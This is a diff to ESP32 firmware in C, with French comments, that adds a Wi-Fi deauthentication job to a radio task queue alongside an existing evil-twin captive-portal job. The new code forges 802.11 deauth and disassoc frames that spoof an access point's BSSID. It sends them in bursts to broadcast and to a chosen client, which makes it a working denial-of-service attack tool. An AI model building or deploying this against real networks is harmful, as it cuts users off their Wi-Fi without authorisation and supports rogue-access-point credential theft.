@@ -25,7 +25,7 @@ struct portal_arg {
     char ssid[33];
 };
 
-static struct portal_arg s_evil_arg;
+_Static_assert(sizeof(struct portal_arg) <= RADIO_JOB_ARG_MAX, "paramètres evil trop grands pour la file");
 
 static esp_err_t job_evil(void *arg)
 {
@@ -73,6 +73,110 @@ static esp_err_t job_idle(void *arg)
     return ESP_OK;
 }
 
+/* ------------------------------- Deauth -------------------------------- */
+
+struct deauth_arg {
+    uint8_t bssid[6];
+    uint8_t client[6];
+    bool have_client;
+    uint8_t channel;
+    uint32_t dur_s;
+};
+
+_Static_assert(sizeof(struct deauth_arg) <= RADIO_JOB_ARG_MAX, "paramètres deauth trop grands pour la file");
+
+static bool parse_mac(const char *s, uint8_t out[6])
+{
+    if (s == NULL || strlen(s) < 17) {
+        return false;
+    }
+    for (int i = 0; i < 6; i++) {
+        unsigned v = 0;
+        for (int k = 0; k < 2; k++) {
+            char c = s[i * 3 + k];
+            unsigned d;
+            if (c >= '0' && c <= '9') {
+                d = (unsigned)(c - '0');
+            } else if (c >= 'a' && c <= 'f') {
+                d = (unsigned)(c - 'a' + 10);
+            } else if (c >= 'A' && c <= 'F') {
+                d = (unsigned)(c - 'A' + 10);
+            } else {
+                return false;
+            }
+            v = (v << 4) | d;
+        }
+        if (i < 5 && s[i * 3 + 2] != ':') {
+            return false;
+        }
+        out[i] = (uint8_t)v;
+    }
+    return true;
+}
+
+static int build_mgmt(uint8_t f[26], uint8_t subtype, const uint8_t bssid[6],
+                      const uint8_t da[6], uint16_t seq, uint8_t reason)
+{
+    memset(f, 0, 26);
+    f[0] = subtype;                                // 0xC0 deauth, 0xA0 disassoc
+    f[1] = 0x00;
+    memcpy(f + 4, da, 6);                          // destinataire
+    memcpy(f + 10, bssid, 6);                      // émetteur = BSSID usurpé
+    memcpy(f + 16, bssid, 6);                      // BSSID
+    f[22] = (uint8_t)((seq & 0x0F) << 4);
+    f[23] = (uint8_t)(seq >> 4);
+    f[24] = reason;
+    return 26;
+}
+
+static esp_err_t job_deauth(void *arg)
+{
+    const struct deauth_arg *a = (const struct deauth_arg *)arg;
+    esp_err_t e = esp_wifi_set_channel(a->channel, WIFI_SECOND_CHAN_NONE);
+    if (e != ESP_OK) {
+        ESP_LOGE(TAG, "deauth : canal %u refusé (%s)", (unsigned)a->channel, esp_err_to_name(e));
+        return e;
+    }
+    static const uint8_t bcast[6] = { 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF };
+    uint8_t frame[26];
+    uint16_t seq = 0;
+    uint32_t sent = 0, tx_err = 0;
+    esp_err_t first_err = ESP_OK;
+    int64_t end = esp_timer_get_time() + (int64_t)a->dur_s * 1000000;
+    ESP_LOGW(TAG, "deauth (lab) : %02x:%02x:%02x:%02x:%02x:%02x canal %u, %u s",
+             (unsigned)a->bssid[0], (unsigned)a->bssid[1], (unsigned)a->bssid[2],
+             (unsigned)a->bssid[3], (unsigned)a->bssid[4], (unsigned)a->bssid[5],
+             (unsigned)a->channel, (unsigned)a->dur_s);
+    while (!radio_should_stop() && esp_timer_get_time() < end) {
+        for (int i = 0; i < DEAUTH_BURST; i++) {
+            esp_err_t tx;
+            build_mgmt(frame, 0xC0, a->bssid, bcast, seq++, 7);          // deauth broadcast
+            tx = esp_wifi_80211_tx(WIFI_IF_STA, frame, (int)sizeof frame, false);
+            if (tx != ESP_OK) { tx_err++; if (first_err == ESP_OK) first_err = tx; }
+            build_mgmt(frame, 0xA0, a->bssid, bcast, seq++, 8);          // disassoc broadcast
+            tx = esp_wifi_80211_tx(WIFI_IF_STA, frame, (int)sizeof frame, false);
+            if (tx != ESP_OK) { tx_err++; if (first_err == ESP_OK) first_err = tx; }
+            if (a->have_client) {
+                build_mgmt(frame, 0xC0, a->bssid, a->client, seq++, 7);
+                tx = esp_wifi_80211_tx(WIFI_IF_STA, frame, (int)sizeof frame, false);
+                if (tx != ESP_OK) { tx_err++; if (first_err == ESP_OK) first_err = tx; }
+                build_mgmt(frame, 0xA0, a->bssid, a->client, seq++, 8);
+                tx = esp_wifi_80211_tx(WIFI_IF_STA, frame, (int)sizeof frame, false);
+                if (tx != ESP_OK) { tx_err++; if (first_err == ESP_OK) first_err = tx; }
+            }
+            vTaskDelay(pdMS_TO_TICKS(DEAUTH_BURST_MS));
+        }
+        sent += DEAUTH_BURST;
+        vTaskDelay(pdMS_TO_TICKS(DEAUTH_PERIOD_MS - DEAUTH_BURST * DEAUTH_BURST_MS > 0
+                                 ? DEAUTH_PERIOD_MS - DEAUTH_BURST * DEAUTH_BURST_MS : 1));
+        radio_wdt_reset();
+    }
+    ESP_LOGW(TAG, "deauth : terminé, %u cycles, %u tx erreur(s)%s%s", sent, tx_err,
+             first_err != ESP_OK ? ", premier code " : "",
+             first_err != ESP_OK ? esp_err_to_name(first_err) : "");
+    return ESP_OK;
+}
+
 /* -------------------------------- STA --------------------------------- */
 
 #define BIT_GOT_IP  (1u << 0)
@@ -84,7 +188,7 @@ struct sta_arg {
     uint32_t timeout_s;
 };
 
-static struct sta_arg s_sta_arg;          // une seule connexion STA à la fois (file FIFO)
+_Static_assert(sizeof(struct sta_arg) <= RADIO_JOB_ARG_MAX, "paramètres STA trop grands pour la file");
 static EventGroupHandle_t s_sta_eg;
 
 static void on_wifi_event(void *arg, esp_event_base_t base, int32_t id, void *data)
@@ -179,17 +283,58 @@ done:
 
 /* ------------------------------ Soumissions --------------------------- */
 
+esp_err_t job_submit_deauth(const char *bssid, const char *client, uint32_t channel, uint32_t dur_s)
+{
+    uint8_t mac[6];
+    uint8_t cli[6];
+    if (!parse_mac(bssid, mac)) {
+        return ESP_ERR_INVALID_ARG;
+    }
+    bool have_client = (client != NULL && client[0] != '\0');
+    if (have_client && !parse_mac(client, cli)) {
+        return ESP_ERR_INVALID_ARG;
+    }
+    if (channel < 1 || channel > 196) {
+        return ESP_ERR_INVALID_ARG;
+    }
+    if (dur_s == 0) {
+        dur_s = DEAUTH_DEFAULT_S;
+    }
+    if (dur_s > DEAUTH_MAX_S) {
+        dur_s = DEAUTH_MAX_S;
+    }
+    struct deauth_arg arg = { 0 };
+    memcpy(arg.bssid, mac, 6);
+    arg.have_client = have_client;
+    if (have_client) {
+        memcpy(arg.client, cli, 6);
+    }
+    arg.channel = (uint8_t)channel;
+    arg.dur_s = dur_s;
+    const radio_job_t job = {
+        .name = "deauth",
+        .needs = WIFI_MODE_STA,
+        .run = job_deauth,
+        .arg = &arg,
+        .arg_size = sizeof arg,
+        .max_s = dur_s + 2,
+    };
+    return radio_submit(&job);
+}
+
 esp_err_t job_submit_evil(const char *ssid, uint32_t dur_s)
 {
     if (ssid == NULL || ssid[0] == '\0' || strlen(ssid) > 32) {
         return ESP_ERR_INVALID_ARG;
     }
-    strlcpy(s_evil_arg.ssid, ssid, sizeof s_evil_arg.ssid);
+    struct portal_arg arg = { 0 };
+    strlcpy(arg.ssid, ssid, sizeof arg.ssid);
     const radio_job_t job = {
         .name = "evil",
         .needs = WIFI_MODE_APSTA,
         .run = job_evil,
-        .arg = &s_evil_arg,
+        .arg = &arg,
+        .arg_size = sizeof arg,
         .max_s = dur_s ? dur_s : MAINT_TIMEOUT_S,
     };
     return radio_submit(&job);
@@ -202,6 +347,7 @@ esp_err_t job_submit_pause(void)
         .needs = WIFI_MODE_STA,
         .run = job_idle,
         .arg = NULL,
+        .arg_size = 0,
         .max_s = 0,
     };
     return radio_submit(&job);
@@ -215,18 +361,19 @@ esp_err_t job_submit_sta(const char *ssid, const char *pass, uint32_t timeout_s)
     if (pass != NULL && strlen(pass) > 63) {
         return ESP_ERR_INVALID_ARG;
     }
-    memset(&s_sta_arg, 0, sizeof s_sta_arg);
-    strlcpy(s_sta_arg.ssid, ssid, sizeof s_sta_arg.ssid);
+    struct sta_arg arg = { 0 };
+    strlcpy(arg.ssid, ssid, sizeof arg.ssid);
     if (pass != NULL) {
-        strlcpy(s_sta_arg.pass, pass, sizeof s_sta_arg.pass);
+        strlcpy(arg.pass, pass, sizeof arg.pass);
     }
-    s_sta_arg.timeout_s = timeout_s ? timeout_s : STA_TIMEOUT_S;
+    arg.timeout_s = timeout_s ? timeout_s : STA_TIMEOUT_S;
     const radio_job_t job = {
         .name = "sta",
         .needs = WIFI_MODE_APSTA,
         .run = job_sta,
-        .arg = &s_sta_arg,
-        .max_s = s_sta_arg.timeout_s + 5,
+        .arg = &arg,
+        .arg_size = sizeof arg,
+        .max_s = arg.timeout_s + 5,
     };
     return radio_submit(&job);
 }
